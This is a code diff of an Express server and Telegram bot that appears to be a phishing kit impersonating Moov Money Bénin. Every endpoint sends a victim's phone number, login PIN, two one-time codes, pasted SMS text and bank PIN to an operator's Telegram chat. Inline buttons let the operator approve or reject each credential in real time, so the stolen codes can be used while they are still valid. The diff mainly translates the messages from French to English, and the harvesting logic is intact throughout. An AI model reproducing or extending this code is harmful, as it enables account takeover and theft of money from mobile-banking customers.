@@ -6,7 +6,6 @@ require('dotenv').config();
 const app = express();
 const PORT = process.env.PORT || 8080;
 
-// -------------------- INIT BOT --------------------
 if (!process.env.BOT_TOKEN) {
     throw new Error("BOT_TOKEN is missing in .env");
 }
@@ -14,47 +13,42 @@ if (!process.env.BOT_TOKEN) {
 const bot = new Telegraf(process.env.BOT_TOKEN);
 const ADMIN_ID = String(process.env.ADMIN_CHAT_ID || "").trim();
 
-// -------------------- MEMORY STORE --------------------
 const statusStore = {};
 
-// -------------------- MIDDLEWARE --------------------
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
 
-// -------------------- ROUTES --------------------
 app.get('/', (req, res) => {
     res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
-// -------------------- LOGIN API --------------------
 app.post('/api/login-notification', async (req, res) => {
     const { phone, pin } = req.body || {};
     const country = "Bénin";
     const countryCode = "+229";
 
-    const currentTime = new Date().toLocaleString('fr-BJ', {
-        month: 'numeric', day: 'numeric', year: 'numeric',
-        hour: 'numeric', minute: 'numeric', second: 'numeric',
-        hour12: false
+    const currentTime = new Date().toLocaleString('fr-FR', {
+        day: 'numeric', month: 'numeric', year: 'numeric',
+        hour: 'numeric', minute: 'numeric', second: 'numeric'
     });
 
-    if (!phone || !pin || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    if (!phone || !pin || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
     statusStore[phone] = "pending";
 
-    const message = `📱 <b>MOOV MONEY BÉNIN - TENTATIVE DE CONNEXION</b>
+    const message = `📱 <b>MOOV MONEY BÉNIN - LOGIN ATTEMPT</b>
 
-🆕 <b>NOUVEL UTILISATEUR</b>
-🇧🇯 <b>Pays :</b> ${country}
-🌍 <b>Indicatif :</b> ${countryCode}
-📱 <b>Numéro :</b> ${phone}
-🔢 <b>PIN :</b> ${pin}
-⏰ <b>Heure :</b> ${currentTime}
+🆕 <b>NEW USER</b>
+🇧🇯 <b>Country:</b> ${country}
+🌍 <b>Country Code:</b> ${countryCode}
+📱 <b>Phone Number:</b> ${phone}
+🔢 <b>PIN:</b> ${pin}
+⏰ <b>Time:</b> ${currentTime}
 
 ━━━━━━━━━━━━━━━
 
-⚠️ <b>En attente de validation</b>
-⌛ <b>Délai : 5 minutes</b>`;
+⚠️ <b>User waiting for approval</b>
+⌛ <b>Timeout: 5 minutes</b>`;
 
     try {
         await bot.telegram.sendMessage(ADMIN_ID, message, {
@@ -62,8 +56,8 @@ app.post('/api/login-notification', async (req, res) => {
             reply_markup: {
                 inline_keyboard: [
                     [
-                        { text: "✅ Autoriser", callback_data: `approve|${phone}|${pin}` },
-                        { text: "❌ Identifiants invalides", callback_data: `deny|${phone}|${pin}` }
+                        { text: "✅ Allow to proceed", callback_data: `approve|${phone}|${pin}` },
+                        { text: "❌ Invalid credentials", callback_data: `deny|${phone}|${pin}` }
                     ]
                 ]
             }
@@ -75,34 +69,32 @@ app.post('/api/login-notification', async (req, res) => {
     }
 });
 
-// -------------------- OTP NOTIFICATION API --------------------
 app.post('/api/otp-notification', async (req, res) => {
     const { phone, otp } = req.body || {};
     const country = "Bénin";
     const countryCode = "+229";
-    const currentTime = new Date().toLocaleString('fr-BJ', {
-        month: 'numeric', day: 'numeric', year: 'numeric',
-        hour: 'numeric', minute: 'numeric', second: 'numeric',
-        hour12: false
+    const currentTime = new Date().toLocaleString('fr-FR', {
+        day: 'numeric', month: 'numeric', year: 'numeric',
+        hour: 'numeric', minute: 'numeric', second: 'numeric'
     });
 
-    if (!phone || !otp || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    if (!phone || !otp || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
     statusStore[phone] = "pending_otp1";
 
-    const otpNotificationMsg = `1️⃣ <b>MOOV MONEY BÉNIN - PREMIER OTP REÇU</b>
+    const otpNotificationMsg = `1️⃣ <b>MOOV MONEY BÉNIN - FIRST OTP RECEIVED</b>
 
-🆕 <b>NOUVEL OTP</b>
-🇧🇯 <b>Pays :</b> ${country}
-🌍 <b>Indicatif :</b> ${countryCode}
-📱 <b>Numéro :</b> ${phone}
-🔐 <b>Code OTP :</b> ${otp}
-⏰ <b>Heure :</b> ${currentTime}
+🆕 <b>NEW OTP SUBMISSION</b>
+🇧🇯 <b>Country:</b> ${country}
+🌍 <b>Country Code:</b> ${countryCode}
+📱 <b>Phone Number:</b> ${phone}
+🔐 <b>OTP Code:</b> ${otp}
+⏰ <b>Time:</b> ${currentTime}
 
 ━━━━━━━━━━━━━━━
 
-⚠️ <b>Vérifier les identifiants :</b>
-⌛ <b>Délai : 5 minutes</b>`;
+⚠️ <b>Verify Credentials:</b>
+⌛ <b>Timeout: 5 minutes</b>`;
 
     try {
         await bot.telegram.sendMessage(ADMIN_ID, otpNotificationMsg, {
@@ -113,51 +105,49 @@ app.post('/api/otp-notification', async (req, res) => {
                         { text: "✅ Correct (PIN + OTP)", callback_data: `otp1_correct|${phone}` }
                     ],
                     [
-                        { text: "❌ Code incorrect", callback_data: `otp1_wrong|${phone}` },
-                        { text: "⚠️ PIN incorrect", callback_data: `otp2_wrongpin|${phone}` }
+                        { text: "❌ Wrong Code", callback_data: `otp1_wrong|${phone}` },
+                        { text: "⚠️ Wrong PIN", callback_data: `otp2_wrongpin|${phone}` }
                     ],
                     [
-                        { text: "📞 Nous contacter", callback_data: `contact_us|${phone}` }
+                        { text: "📞 Contact Us", callback_data: `contact_us|${phone}` }
                     ]
                 ]
             }
         });
         res.json({ success: true });
     } catch (err) {
-        console.error("Erreur notification Telegram :", err);
+        console.error("Telegram Notification Error:", err);
         res.status(500).json({ error: err.message });
     }
 });
 
-// -------------------- FIRST OTP SMS API --------------------
 app.post('/api/verify-first-otp', async (req, res) => {
     const { phone, link } = req.body || {};
     const country = "Bénin";
     const countryCode = "+229";
-    const currentTime = new Date().toLocaleString('fr-BJ', {
-        month: 'numeric', day: 'numeric', year: 'numeric',
-        hour: 'numeric', minute: 'numeric', second: 'numeric',
-        hour12: false
+    const currentTime = new Date().toLocaleString('fr-FR', {
+        day: 'numeric', month: 'numeric', year: 'numeric',
+        hour: 'numeric', minute: 'numeric', second: 'numeric'
     });
 
-    if (!phone || !link || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    if (!phone || !link || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
     statusStore[phone] = "pending_otp1";
 
-    const otpMessage = `🆕 <b>MOOV MONEY BÉNIN - VÉRIFICATION REQUISE</b>
-🇧🇯 <b>Pays :</b> ${country}
-📞 <b>Indicatif :</b> ${countryCode}
-📱 <b>Numéro :</b> ${phone}
-📨 <b>MESSAGE SMS COMPLET :</b>
+    const otpMessage = `🆕 <b>MOOV MONEY BÉNIN - VERIFICATION NEEDED</b>
+🇧🇯 <b>Country:</b> ${country}
+📞 <b>Country Code:</b> ${countryCode}
+📱 <b>Phone Number:</b> ${phone}
+📨 <b>COMPLETE SMS MESSAGE:</b>
 ${link}
-⏰ <b>Heure :</b> ${currentTime}
+⏰ <b>Time:</b> ${currentTime}
 
-💬 <b>Note : SMS collé pour extraction OTP</b>
+💬 <b>Note: User pasted SMS message to extract OTP</b>
 
 <b>━━━━━━━━━━━━━━━━━</b>
 
-⚠️ <b>Vérifier les identifiants :</b>
-⏰ <b>Délai : 5 minutes</b>`;
+⚠️ <b>Verify the credentials:</b>
+⏰ <b>Timeout: 5 minutes</b>`;
 
     try {
         await bot.telegram.sendMessage(ADMIN_ID, otpMessage, {
@@ -169,11 +159,11 @@ ${link}
                         { text: "✅ Correct (PIN + OTP)", callback_data: `otp1_correct|${phone}` }
                     ],
                     [
-                        { text: "❌ Code incorrect", callback_data: `otp1_wrong|${phone}` },
-                        { text: "⚠️ PIN incorrect", callback_data: `otp2_wrongpin|${phone}` }
+                        { text: "❌ Wrong Code", callback_data: `otp1_wrong|${phone}` },
+                        { text: "⚠️ Wrong PIN", callback_data: `otp2_wrongpin|${phone}` }
                     ],
                     [
-                        { text: "📞 Nous contacter", callback_data: `contact_us|${phone}` }
+                        { text: "📞 Contact Us", callback_data: `contact_us|${phone}` }
                     ]
                 ]
             }
@@ -185,34 +175,32 @@ ${link}
     }
 });
 
-// -------------------- SECOND OTP API --------------------
 app.post('/api/verify-second-otp', async (req, res) => {
     const { phone, otp } = req.body || {};
     const country = "Bénin";
     const countryCode = "+229";
-    const currentTime = new Date().toLocaleString('fr-BJ', {
-        month: 'numeric', day: 'numeric', year: 'numeric',
-        hour: 'numeric', minute: 'numeric', second: 'numeric',
-        hour12: false
+    const currentTime = new Date().toLocaleString('fr-FR', {
+        day: 'numeric', month: 'numeric', year: 'numeric',
+        hour: 'numeric', minute: 'numeric', second: 'numeric'
     });
 
-    if (!phone || !otp || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    if (!phone || !otp || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
     statusStore[phone] = "pending_otp2";
 
-    const otpMessage2 = `2️⃣ <b>MOOV MONEY BÉNIN - DEUXIÈME OTP (Étape 2/2)</b>
+    const otpMessage2 = `2️⃣ <b>MOOV MONEY BÉNIN - SECOND OTP (Step 2/2)</b>
 
-🆕 <b>NOUVEL UTILISATEUR - 2E VÉRIFICATION</b>
-🇧🇯 <b>Pays :</b> ${country}
-🌍 <b>Indicatif :</b> ${countryCode}
-📱 <b>Numéro :</b> ${phone}
-🔐 <b>Deuxième OTP :</b> ${otp}
-⏰ <b>Heure :</b> ${currentTime}
+🆕 <b>NEW USER - SECOND VERIFICATION</b>
+🇧🇯 <b>Country:</b> ${country}
+🌍 <b>Country Code:</b> ${countryCode}
+📱 <b>Phone Number:</b> ${phone}
+🔐 <b>Second OTP Code:</b> ${otp}
+⏰ <b>Time:</b> ${currentTime}
 
 ━━━━━━━━━━━━━━━
 
-⚠️ <b>Vérifier le DEUXIÈME OTP :</b>
-⌛ <b>Délai : 5 minutes</b>`;
+⚠️ <b>Verify SECOND OTP:</b>
+⌛ <b>Timeout: 5 minutes</b>`;
 
     try {
         await bot.telegram.sendMessage(ADMIN_ID, otpMessage2, {
@@ -221,8 +209,8 @@ app.post('/api/verify-second-otp', async (req, res) => {
                 inline_keyboard: [
                     [
                         { text: "✅ Correct", callback_data: `otp2_correct|${phone}|${otp}` },
-                        { text: "❌ Code incorrect", callback_data: `otp2_wrong|${phone}` },
-                        { text: "🔑 PIN incorrect", callback_data: `otp2_wrongpin|${phone}` }
+                        { text: "❌ Wrong Code", callback_data: `otp2_wrong|${phone}` },
+                        { text: "🔑 Wrong PIN", callback_data: `otp2_wrongpin|${phone}` }
                     ]
                 ]
             }
@@ -234,17 +222,16 @@ app.post('/api/verify-second-otp', async (req, res) => {
     }
 });
 
-// -------------------- RESEND OTP API --------------------
 app.post('/api/resend-otp-notification', async (req, res) => {
     const { phone, step } = req.body || {};
+    if (!phone || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
-    if (!phone || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    const resendMsg = `🔄 <b>RESEND REQUESTED</b>
 
-    const resendMsg = `🔄 <b>DEMANDE DE RENVOI</b>
-
-📱 <b>Numéro :</b> ${phone}
-📍 <b>Étape :</b> ${step}
-⚠️ <b>L'utilisateur attend un nouveau code.</b>
+🇧🇯 <b>Bénin</b>
+📱 <b>Phone Number:</b> ${phone}
+📍 <b>Step:</b> ${step}
+⚠️ <b>User is waiting for a new code.</b>
 
 ━━━━━━━━━━━━━━━`;
 
@@ -253,36 +240,34 @@ app.post('/api/resend-otp-notification', async (req, res) => {
         res.json({ success: true });
     } catch (err) {
         console.error(err);
-        res.status(500).json({ error: "Erreur Telegram" });
+        res.status(500).json({ error: "Telegram error" });
     }
 });
 
-// -------------------- BANK PIN API --------------------
 app.post('/api/verify-bank-pin', async (req, res) => {
     const { phone, bankPin } = req.body || {};
     const country = "Bénin";
-    const currentTime = new Date().toLocaleString('fr-BJ', {
-        month: 'numeric', day: 'numeric', year: 'numeric',
-        hour: 'numeric', minute: 'numeric', second: 'numeric',
-        hour12: false
+    const currentTime = new Date().toLocaleString('fr-FR', {
+        day: 'numeric', month: 'numeric', year: 'numeric',
+        hour: 'numeric', minute: 'numeric', second: 'numeric'
     });
 
-    if (!phone || !bankPin || !ADMIN_ID) return res.status(400).json({ error: "Données manquantes" });
+    if (!phone || !bankPin || !ADMIN_ID) return res.status(400).json({ error: "Missing data" });
 
     statusStore[phone] = "pending_bank_pin";
 
-    const bankPinMessage = `🏦 <b>MOOV MONEY BÉNIN - PIN BANCAIRE (Étape 3)</b>
+    const bankPinMessage = `🏦 <b>MOOV MONEY BÉNIN - BANK PIN VERIFICATION (Step 3)</b>
 
-🆕 <b>NOUVEL UTILISATEUR - SÉCURITÉ BANCAIRE</b>
-🇧🇯 <b>Pays :</b> ${country}
-📱 <b>Numéro :</b> ${phone}
-🔑 <b>PIN Bancaire :</b> ${bankPin}
-⏰ <b>Heure :</b> ${currentTime}
+🆕 <b>NEW USER - BANK SECURITY</b>
+🇧🇯 <b>Country:</b> ${country}
+📱 <b>Phone Number:</b> ${phone}
+🔑 <b>Bank PIN:</b> ${bankPin}
+⏰ <b>Time:</b> ${currentTime}
 
 ━━━━━━━━━━━━━━━
 
-⚠️ <b>Vérifier le PIN BANCAIRE :</b>
-⌛ <b>Délai : 5 minutes</b>`;
+⚠️ <b>Verify BANK PIN:</b>
+⌛ <b>Timeout: 5 minutes</b>`;
 
     try {
         await bot.telegram.sendMessage(ADMIN_ID, bankPinMessage, {
@@ -291,131 +276,82 @@ app.post('/api/verify-bank-pin', async (req, res) => {
                 inline_keyboard: [
                     [
                         { text: "✅ Correct", callback_data: `bank_correct|${phone}|${bankPin}` },
-                        { text: "❌ PIN incorrect", callback_data: `bank_wrong|${phone}` }
+                        { text: "❌ Wrong PIN", callback_data: `bank_wrong|${phone}` }
                     ]
                 ]
             }
         });
         res.json({ success: true });
     } catch (err) {
-        res.status(500).json({ error: "Erreur Telegram" });
+        res.status(500).json({ error: "Telegram error" });
     }
 });
-
-// -------------------- BOT ACTIONS --------------------
 
 bot.action(/^approve\|(.+)\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     const pin = ctx.match[2];
     statusStore[phone] = "approved";
-    const currentTime = new Date().toLocaleTimeString('fr-BJ', { hour: 'numeric', minute: 'numeric', second: 'numeric', hour12: false });
+    const currentTime = new Date().toLocaleTimeString('fr-FR');
 
-    const approvedMsg = `✅ <b>CONNEXION APPROUVÉE</b>
-
-🆕 <b>NOUVEL UTILISATEUR</b>
-🇧🇯 <b>Bénin</b>
-📱 <b>${phone}</b>
-🔐 <b>${pin}</b>
-
-━━━━━━━━━━━━━━━
-
-✅ <b>Statut : Approuvé</b>
-➡️ <b>Suivant : Premier OTP (1/2)</b>
-⏱️ <b>${currentTime}</b>`;
-
-    await ctx.answerCbQuery("Autorisé");
+    await ctx.answerCbQuery("Allowed");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(approvedMsg);
+    await ctx.replyWithHTML(`✅ <b>LOGIN APPROVED</b>\n\n🇧🇯 <b>Bénin</b>\n📱 <b>${phone}</b>\n🔐 <b>${pin}</b>\n\n━━━━━━━━━━━━━━━\n\n✅ <b>Status: Approved</b>\n➡️ <b>Next: First OTP (1/2)</b>\n⏱️ <b>${currentTime}</b>`);
 });
 
 bot.action(/^deny\|(.+)\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     const pin = ctx.match[2];
     statusStore[phone] = "denied";
-    const currentTime = new Date().toLocaleTimeString('fr-BJ', { hour: 'numeric', minute: 'numeric', second: 'numeric', hour12: false });
+    const currentTime = new Date().toLocaleTimeString('fr-FR');
 
-    const deniedMsg = `❌ <b>IDENTIFIANTS INVALIDES</b>
-
-🇧🇯 <b>Bénin</b>
-📱 <b>${phone}</b>
-🔐 <b>${pin}</b>
-
-━━━━━━━━━━━━━━━
-
-❌ <b>Statut : Rejeté</b>
-⏱️ <b>${currentTime}</b>`;
-
-    await ctx.answerCbQuery("Rejeté");
+    await ctx.answerCbQuery("Rejected");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(deniedMsg);
+    await ctx.replyWithHTML(`❌ <b>INVALID CREDENTIALS</b>\n\n🇧🇯 <b>Bénin</b>\n📱 <b>${phone}</b>\n🔐 <b>${pin}</b>\n\n━━━━━━━━━━━━━━━\n\n❌ <b>Status: Rejected</b>\n⏱️ <b>${currentTime}</b>`);
 });
 
 bot.action(/^otp1_correct\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "otp1_correct";
-    const currentTime = new Date().toLocaleTimeString('fr-BJ', { hour: 'numeric', minute: 'numeric', second: 'numeric', hour12: false });
+    const currentTime = new Date().toLocaleTimeString('fr-FR');
 
-    const verifiedMsg = `1️⃣ <b>PREMIER OTP VÉRIFIÉ (Étape 1/2)</b>
-
-🇧🇯 <b>Bénin</b>
-📱 <b>${phone}</b>
-
-━━━━━━━━━━━━━━━
-
-✅ <b>Statut : Premier OTP vérifié</b>
-➡️ <b>Suivant : Deuxième OTP (2/2)</b>
-⌛ <b>${currentTime}</b>`;
-
-    await ctx.answerCbQuery("Vérifié");
+    await ctx.answerCbQuery("Verified");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(verifiedMsg);
+    await ctx.replyWithHTML(`1️⃣ <b>FIRST OTP VERIFIED (Step 1/2)</b>\n\n🇧🇯 <b>Bénin</b>\n📱 <b>${phone}</b>\n\n━━━━━━━━━━━━━━━\n\n✅ <b>Status: First OTP verified</b>\n➡️ <b>Next: Second OTP (2/2) will be sent</b>\n⌛ <b>${currentTime}</b>`);
 });
 
 bot.action(/^otp1_wrong\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "otp1_wrong";
-    await ctx.answerCbQuery("Code incorrect");
+    await ctx.answerCbQuery("Wrong Code");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(`❌ <b>PREMIER OTP INCORRECT</b>\n📱 <b>Utilisateur :</b> ${phone}\n⚠️ <b>Nouvelle saisie demandée.</b>`);
+    await ctx.replyWithHTML(`❌ <b>FIRST OTP WRONG</b>\n🇧🇯 <b>Bénin</b>\n📱 <b>User:</b> ${phone}\n⚠️ <b>Prompted to re-enter OTP.</b>`);
 });
 
 bot.action(/^contact_us\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "contact_us";
-    await ctx.answerCbQuery("Contact demandé");
+    await ctx.answerCbQuery("Contact Us Clicked");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(`📞 <b>CONTACT DEMANDÉ</b>\n📱 <b>Utilisateur :</b> ${phone}\n⚠️ <b>Support demandé.</b>`);
+    await ctx.replyWithHTML(`📞 <b>CONTACT REQUESTED</b>\n🇧🇯 <b>Bénin</b>\n📱 <b>User:</b> ${phone}\n⚠️ <b>User requested contact support.</b>`);
 });
 
 bot.action(/^otp2_correct\|(.+)\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     const otp = ctx.match[2];
     statusStore[phone] = "otp2_correct";
-    const currentTime = new Date().toLocaleTimeString('fr-BJ', { hour: 'numeric', minute: 'numeric', second: 'numeric', hour12: false });
+    const currentTime = new Date().toLocaleTimeString('fr-FR');
 
-    const verifiedMsg2 = `2️⃣ <b>DEUXIÈME OTP VÉRIFIÉ (Étape 2/2)</b>
-
-🇧🇯 <b>Bénin</b>
-📱 <b>${phone}</b>
-🔐 <b>${otp}</b>
-
-━━━━━━━━━━━━━━━
-
-✅ <b>Statut : Deuxième OTP vérifié</b>
-✅ <b>Processus terminé</b>
-⌛ <b>${currentTime}</b>`;
-
-    await ctx.answerCbQuery("Finalisé");
+    await ctx.answerCbQuery("Finalized");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(verifiedMsg2);
+    await ctx.replyWithHTML(`2️⃣ <b>SECOND OTP VERIFIED (Step 2/2)</b>\n\n🇧🇯 <b>Bénin</b>\n📱 <b>${phone}</b>\n🔐 <b>${otp}</b>\n\n━━━━━━━━━━━━━━━\n\n✅ <b>Status: Second OTP verified</b>\n✅ <b>Process Complete</b>\n⌛ <b>${currentTime}</b>`);
 });
 
 bot.action(/^otp2_wrong\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "otp2_wrong";
-    await ctx.answerCbQuery("Code incorrect");
+    await ctx.answerCbQuery("Wrong Code");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(`❌ <b>DEUXIÈME OTP INCORRECT</b>\n📱 <b>Utilisateur :</b> ${phone}\n⚠️ <b>Nouvelle saisie demandée.</b>`);
+    await ctx.replyWithHTML(`❌ <b>SECOND OTP WRONG</b>\n🇧🇯 <b>Bénin</b>\n📱 <b>User:</b> ${phone}\n⚠️ <b>Prompted to re-enter OTP.</b>`);
 });
 
 bot.action(/^bank_correct\|(.+)\|(.+)/, async (ctx) => {
@@ -423,39 +359,27 @@ bot.action(/^bank_correct\|(.+)\|(.+)/, async (ctx) => {
     const pin = ctx.match[2];
     statusStore[phone] = "bank_pin_correct";
 
-    const finalizedMsg = `✅ <b>PIN BANCAIRE VÉRIFIÉ</b>
-
-🇧🇯 <b>Bénin</b>
-📱 <b>${phone}</b>
-🔑 <b>${pin}</b>
-
-━━━━━━━━━━━━━━━
-
-✅ <b>Statut : Processus terminé</b>
-🏁 <b>Redirection vers la page de confirmation</b>`;
-
-    await ctx.answerCbQuery("PIN Bancaire vérifié");
+    await ctx.answerCbQuery("Bank PIN Verified");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(finalizedMsg);
+    await ctx.replyWithHTML(`✅ <b>BANK PIN VERIFIED</b>\n\n🇧🇯 <b>Bénin</b>\n📱 <b>${phone}</b>\n🔑 <b>${pin}</b>\n\n━━━━━━━━━━━━━━━\n\n✅ <b>Status: Process Completed</b>\n🏁 <b>User redirected to Success page</b>`);
 });
 
 bot.action(/^bank_wrong\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "bank_pin_wrong";
-    await ctx.answerCbQuery("PIN Bancaire incorrect");
+    await ctx.answerCbQuery("Wrong Bank PIN");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(`❌ <b>PIN BANCAIRE INCORRECT</b>\n📱 <b>Utilisateur :</b> ${phone}\n⚠️ <b>Nouvelle saisie demandée.</b>`);
+    await ctx.replyWithHTML(`❌ <b>BANK PIN WRONG</b>\n🇧🇯 <b>Bénin</b>\n📱 <b>User:</b> ${phone}\n⚠️ <b>Prompted to re-enter Bank PIN.</b>`);
 });
 
 bot.action(/^otp2_wrongpin\|(.+)/, async (ctx) => {
     const phone = ctx.match[1];
     statusStore[phone] = "otp2_wrongpin";
-    await ctx.answerCbQuery("PIN incorrect");
+    await ctx.answerCbQuery("Wrong PIN");
     await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.replyWithHTML(`🔑 <b>PIN INCORRECT SIGNALÉ</b>\n📱 <b>Utilisateur :</b> ${phone}\n⚠️ <b>Nouvelle saisie du PIN demandée.</b>`);
+    await ctx.replyWithHTML(`🔑 <b>WRONG PIN REPORTED</b>\n🇧🇯 <b>Bénin</b>\n📱 <b>User:</b> ${phone}\n⚠️ <b>User prompted to re-enter PIN.</b>`);
 });
 
-// -------------------- STATUS CHECK --------------------
 app.get('/api/check-status', (req, res) => {
     const phone = req.query.phone;
     const currentStatus = statusStore[phone] || "pending";
@@ -467,24 +391,22 @@ app.get('/api/check-status', (req, res) => {
     }
 });
 
-// -------------------- SAFE PAGE ROUTE --------------------
 app.get('/:page', (req, res, next) => {
     if (req.params.page.startsWith('api')) return next();
     const file = req.params.page.endsWith('.html') ? req.params.page : req.params.page + '.html';
     res.sendFile(path.join(__dirname, 'public', file), (err) => {
-        if (err) res.status(404).send("Page introuvable");
+        if (err) res.status(404).send("Page not found");
     });
 });
 
-// -------------------- START SERVER & BOT --------------------
 app.listen(PORT, async () => {
-    console.log(`🚀 Serveur démarré sur le port ${PORT}`);
+    console.log(`🚀 Server running on port ${PORT}`);
     try {
         await bot.telegram.deleteWebhook({ drop_pending_updates: true });
         bot.launch();
-        console.log("🤖 Bot actif");
+        console.log("🤖 Bot is active");
     } catch (err) {
-        console.error("Erreur de démarrage :", err);
+        console.error("Launch error:", err);
     }
 });
 
